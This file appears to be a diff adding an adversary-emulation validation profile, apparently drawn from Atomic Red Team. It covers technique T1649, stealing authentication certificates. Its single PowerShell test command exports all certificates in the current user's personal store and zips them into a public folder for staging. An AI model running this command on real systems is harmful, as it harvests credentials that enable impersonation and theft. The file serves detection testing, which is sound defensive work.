@@ -1,0 +1,23 @@
+{
+  "profile_id": "profile_t1649",
+  "name": "T1649: Steal or Forge Authentication Certificates",
+  "tactical_phase": "Host Validation",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1649.",
+  "technique_ids": [
+    "T1649"
+  ],
+  "chain_sequence": [
+    1
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1649",
+      "technique_name": "Steal or Forge Authentication Certificates",
+      "name": "Staging Local Certificates via Export-Certificate",
+      "auto_generated_guid": "eb121494-82d1-4148-9e2b-e624e03fbf3d",
+      "executor": "powershell",
+      "command": "$archive=\"$env:PUBLIC\\T1649\\atomic_certs.zip\"\n$exfilpath=\"$env:PUBLIC\\T1649\\certs\"\nAdd-Type -assembly \"system.io.compression.filesystem\"\nRemove-Item $(split-path $exfilpath) -Recurse -Force -ErrorAction Ignore\nmkdir $exfilpath | Out-Null\nforeach ($cert in (gci Cert:\\CurrentUser\\My)) { Export-Certificate -Cert $cert -FilePath $exfilpath\\$($cert.FriendlyName).cer}\n[io.compression.zipfile]::CreateFromDirectory($exfilpath, $archive)\n"
+    }
+  ]
+}
